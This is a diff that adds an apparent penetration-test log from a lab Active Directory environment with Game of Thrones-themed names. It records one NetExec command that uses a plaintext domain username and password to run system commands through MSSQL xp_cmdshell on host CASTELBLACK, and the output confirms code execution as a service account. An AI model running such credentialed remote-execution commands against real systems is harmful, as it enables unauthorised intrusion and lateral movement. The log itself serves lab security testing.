@@ -1,0 +1,13 @@
+# 2026-06-27T10:11:56-10:00
+# phase: 4.4_lateral-movement
+# tag:   04_mssql-xpcmdshell
+# command: nxc mssql 192.168.56.22 -u jon.snow -p iknownothing -d north.sevenkingdoms.local -x 'whoami && hostname && systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"'
+---
+MSSQL                    192.168.56.22   1433   CASTELBLACK      [*] Windows 10 / Server 2019 Build 17763 (name:CASTELBLACK) (domain:north.sevenkingdoms.local) (EncryptionReq:False)
+MSSQL                    192.168.56.22   1433   CASTELBLACK      [+] north.sevenkingdoms.local\jon.snow:iknownothing (Pwn3d!)
+MSSQL                    192.168.56.22   1433   CASTELBLACK      [+] Executed command via mssqlexec
+MSSQL                    192.168.56.22   1433   CASTELBLACK      north\sql_svc
+MSSQL                    192.168.56.22   1433   CASTELBLACK      castelblack
+MSSQL                    192.168.56.22   1433   CASTELBLACK      OS Name:                   Microsoft Windows Server 2019 Datacenter Evaluation
+MSSQL                    192.168.56.22   1433   CASTELBLACK      OS Version:                10.0.17763 N/A Build 17763
+MSSQL                    192.168.56.22   1433   CASTELBLACK      System Type:               x64-based PC
